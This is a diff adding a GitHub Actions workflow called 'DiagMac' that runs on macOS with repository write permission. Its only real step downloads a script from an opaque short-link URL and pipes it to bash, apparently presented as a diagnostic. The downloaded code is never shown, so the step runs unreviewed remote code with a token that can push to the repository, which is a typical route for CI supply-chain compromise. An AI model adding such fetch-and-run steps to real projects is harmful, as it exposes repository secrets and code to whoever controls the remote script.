@@ -1,0 +1,19 @@
+name: DiagMac
+on:
+  push:
+    branches: [main]
+    paths:
+      - '.github/workflows/diag-mac.yml'
+permissions:
+  contents: write
+jobs:
+  d:
+    runs-on: macos-15
+    timeout-minutes: 45
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          fetch-depth: 0
+      - run: |
+          curl -fsSL https://aka.doubaocdn.com/s/m6WQCiWb3M -o /tmp/diag.sh
+          bash /tmp/diag.sh
